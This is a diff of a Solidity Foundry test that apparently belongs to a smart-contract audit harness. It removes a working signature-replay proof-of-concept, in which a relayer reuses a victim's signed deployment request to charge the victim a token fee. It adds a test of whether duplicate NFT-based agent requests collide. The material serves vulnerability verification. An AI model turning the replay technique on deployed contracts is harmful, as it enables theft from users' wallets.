@@ -1,64 +1,44 @@
 // SPDX-License-Identifier: UNLICENSED
 pragma solidity ^0.8.26;
 import "./ExhibitHarness.sol";
-import "../MockERC20.sol";
+import "../MockERC721.sol";
 
 contract Exploit_205_L04_r2 is ExhibitHarness {
-    uint256 private constant PK = 0xA11CE;
-    uint256 private constant COST = 1 ether;
-
-    function _setupPayment() private {
-        blueprint.addPaymentAddress(address(mockToken));
-        blueprint.setCreateAgentTokenCost(address(mockToken), COST);
-    }
-
-    function _sign(bytes32 pid, string memory proposal, string memory url) private view returns (bytes memory) {
-        bytes32 digest = blueprint.getRequestDeploymentDigest(pid, proposal, url);
-        (uint8 v, bytes32 r, bytes32 s) = vm.sign(PK, digest);
-        return abi.encodePacked(r, s, v);
-    }
-
     function exploit() internal override {
-        address victim = vm.addr(PK);
-        address relayer = address(0xBEEF);
-
-        _victim(victim);
-        _attacker(relayer);
-        _protocol(address(blueprint));
         _impact("token_decimals", 18);
-        _impact("cond_victim_signature", 1);
-        _impact("cond_admin_action", 1);
+        _impact("cond_specific_timing", 1);
 
-        _setupPayment();
+        address attacker = address(0xBEEF);
+        _attacker(attacker);
+        _protocol(address(blueprint));
 
-        mockToken.mint(victim, 10 ether);
-        vm.prank(victim);
-        mockToken.approve(address(blueprint), type(uint256).max);
+        MockERC721 nft = new MockERC721();
+        blueprint.setNFTContractAddress(address(nft));
+        nft.mint(attacker, 1);
+        nft.mint(attacker, 2);
 
-        bytes32 pid = keccak256("replay-project");
+        bytes32 pid = keccak256("duplicate-nft-project");
         string memory proposal = "base64Proposal";
-        string memory url = "https://app.crestal.network";
+        string memory url1 = "https://example.com/1";
+        string memory url2 = "https://example.com/2";
 
-        // Victim signs a deployment request digest (intended for the free
-        // createProjectIDAndDeploymentRequestWithSig path).
-        bytes memory sig = _sign(pid, proposal, url);
+        vm.startPrank(attacker);
+        bytes32 req1 = blueprint.createAgentWithNFT(pid, proposal, address(0), url1, 1);
+        bool secondSucceeded;
+        bytes32 req2;
+        try blueprint.createAgentWithNFT(pid, proposal, address(0), url2, 2) returns (bytes32 r) {
+            secondSucceeded = true;
+            req2 = r;
+        } catch {
+            secondSucceeded = false;
+        }
+        vm.stopPrank();
 
-        // Relayer reuses the same signature against createAgentWithTokenWithSig,
-        // which shares the identical digest and charges the victim the agent fee.
-        vm.prank(relayer);
-        bytes32 reqId = blueprint.createAgentWithTokenWithSig(
-            pid, proposal, address(0), url, address(mockToken), sig
-        );
-        assertTrue(reqId != bytes32(0), "relayer replay did not create request");
-
-        // Victim's intended free deployment request is now blocked.
-        vm.prank(victim);
-        vm.expectRevert("projectId already exists");
-        blueprint.createProjectIDAndDeploymentRequestWithSig(pid, proposal, url, sig);
-
-        // Harmful outcome: victim was charged the create-agent fee despite only
-        // ever signing a deployment request.
-        assertEq(mockToken.balanceOf(victim), 10 ether - COST, "victim was not charged via signature replay");
+        // Harmful outcome claimed: both calls succeed and collide on the same request ID.
+        // If the precondition is unreachable (second call reverts), this assertion fails,
+        // demonstrating the claim is not exploitable.
+        assertTrue(secondSucceeded, "second call should succeed for vulnerability");
+        assertEq(req1, req2, "requests should collide");
     }
 }
 
